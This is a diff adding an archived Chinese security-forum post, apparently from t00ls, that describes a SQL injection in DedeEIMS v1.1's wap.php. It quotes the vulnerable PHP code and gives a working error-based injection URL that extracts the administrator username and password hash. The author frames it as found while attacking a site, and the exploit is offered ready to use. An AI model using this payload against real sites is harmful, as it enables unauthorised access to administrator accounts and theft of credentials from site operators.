@@ -1,0 +1,204 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>dedeeims v1.1 SQL Injection</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>dedeeims v1.1 SQL Injection</h1>
+
+<div class="meta">
+
+作者：neutrino
+
+<br>
+
+发布时间：2013-05-04 23:10:59
+
+<br>
+
+浏览：8865
+
+&nbsp;&nbsp;
+
+评论：43
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">dedeeims v1.1 SQL Injection</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-05-04 23:10:59</span>
+<span class="meta_comments"><a href="articles-22698.html#comments">43</a></span>
+                        <span class="meta_author"><a href="members-profile-5889.html" title="neutrino" rel="author" class="article-meta-data"><i class="fa fa-user"></i>neutrino</a></span>
+                        <span class="meta_eyes">8865</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+前几天搞站第一次遇到,御剑的指纹识别出dedecms，但是没想到打开一看，原来是它亲戚。我操。<br>
+<br>
+wap.php<div id="code0"><pre><code class="php">......<br>
+else if($action=='list')<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $nrow = $dsql-&gt;GetOne("Select * From `#@__arctype` where ID='$id' ");<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if($nrow['ishidden']==1) exit();<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $typename = ConvertStr($nrow['typename']);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $typeid = $nrow['id'];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $catcontect = '';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $userLang = $nrow['lang'];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if($nrow['ispart']==3)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $catcontect = html2wml($nrow['content']);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $trow = $dsql-&gt;GetOne("Select id,typename From `#@__arctype` where lang='$userLang' And&nbsp;&nbsp;reid=0 ");<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $langname = ConvertStr($trow['typename']);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $langid = $trow['id'];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; //当前栏目下级分类<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $dsql-&gt;SetQuery("Select ID,typename From `#@__arctype` where reID='$id' And channeltype=1 And ishidden=0 And ispart&lt;&gt;2 order by sortrank");<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $dsql-&gt;Execute();<br>
+&nbsp; &nbsp; &nbsp; &nbsp; while($row=$dsql-&gt;GetObject())<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $channellistnext .= "&lt;a href='wap.php?action=list&amp;amp;id={$row-&gt;ID}'&gt;".ConvertStr($row-&gt;typename)."&lt;/a&gt; ";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; //栏目内容(分页输出)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $sids = GetSonIds($id,1,true);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $varlist = "cfg_webname,typename,channellist,channellistnext,cfg_templeturl";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; ConvertCharset($varlist);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; require_once(dirname(__FILE__)."/include/datalistcp.class.php");<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $dlist = new DataListCP();<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $dlist-&gt;SetTemplet($cfg_templets_dir."/wap/list.wml");<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $dlist-&gt;pageSize = 10;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $dlist-&gt;SetParameter("action","list");<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $dlist-&gt;SetParameter("id",$id);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $dlist-&gt;SetSource("Select ID,title,pubdate,click From `#@__archives` where typeid in($sids) And arcrank=0 order by ID desc"); //注入<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $dlist-&gt;Display();<br>
+&nbsp; &nbsp; &nbsp; &nbsp; exit();<br>
+}<br>
+.......</code></pre></div>include/channelunit.func.php<div id="code1"><pre><code class="php">//获得某id的所有下级id<br>
+function GetSonIds($id,$channel=0,$addthis=true)<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; global $_Cs;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $GLOBALS['idArray'] = array();<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if( !is_array($_Cs) )<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; require_once(DEDEROOT."/data/cache/inc_catalog_base.inc");<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; GetSonIdsLogic($id,$_Cs,$channel,$addthis);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $rquery = join(',',$GLOBALS['idArray']);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; return $rquery;<br>
+}<br>
+<br>
+//递归逻辑<br>
+function GetSonIdsLogic($id,$sArr,$channel=0,$addthis=false)<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if($id!=0 &amp;&amp; $addthis)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $GLOBALS['idArray'][$id] = $id;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; foreach($sArr as $k=&gt;$v)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if( $v[0]==$id &amp;&amp; ($channel==0 || $v[1]==$channel ))<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; GetSonIdsLogic($k,$sArr,$channel,true);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+}</code></pre></div>EXP&nbsp;&nbsp;//本来不会写，参考c4rp3nt3r <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.0x50sec.org%2Fcode-audits%2F2013%2F01%2Fid%2F1506%2F" target="_blank">dedecms EXP</a><div id="code2"><pre><code class="sql">[url]http://10.1.1.129/DedeEIMS_1.1/wap.php?action=list&amp;id=1[/url] or @`'`=1 and (SELECT 1 FROM (select count(*),concat(floor(rand(0)*2),(substring((select+CONCAT(0x7c,userid,0x7c,pwd)+from+`%23@__admin`+limit+0,1),1,62)))a from information_schema.tables group by a)b) and @`'`=0</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/1305042303a76550d5e9c849c6.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/1305042303a76550d5e9c849c6.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/1305042303847754581f42d5f0.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/1305042303847754581f42d5f0.jpg" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/58/89_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5889.html"><span>neutrino</span></a><span class="posts">22篇文章</span><span class="posts">237篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
